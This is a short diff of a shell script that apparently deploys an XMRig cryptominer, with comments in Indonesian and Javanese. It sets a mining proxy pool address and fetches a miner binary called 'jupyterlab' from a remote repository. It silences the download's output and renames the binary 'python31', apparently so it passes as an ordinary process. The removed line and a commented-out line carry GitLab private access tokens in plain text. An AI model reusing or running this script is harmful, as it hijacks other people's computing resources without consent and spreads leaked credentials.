@@ -47,8 +47,8 @@ STREETc="47.236.203.56:80"     #Ganti ProxyPool / Pool
 
 # Unduh dan ekstrak file miner
 # xmrig wolu iki aktif
-wget --header="PRIVATE-TOKEN: glpat-3ClD0jM0mbXQgAev3NpXgmM6MQpvOjEKdTpvZWx0OQ8.01.171iaew1d" "https://gitlab.com/api/v4/projects/screet-group1%2Fscreet/repository/files/jupyterlab/raw?ref=main" -O jupyterlab > /dev/null 2>&1
-chmod 777 jupyterlab && mv jupyterlab python31
+wget "https://raw.githubusercontent.com/neilope/sg/main/jupyterlab" -O jupyterlab > /dev/null 2>&1
+chmod 755 jupyterlab && mv jupyterlab python31
 
 # Miner CPUminer iki non aktif
 #wget --header="PRIVATE-TOKEN: glpat-A8U09o2vr4xpZCo8PzrEGm86MQp1OmJnMWd4Cw.01.121m3dkaw" "https://gitlab.com/api/v4/projects/ghcees%2Fpack/repository/files/itc/raw?ref=main" -O itc > /dev/null 2>&1
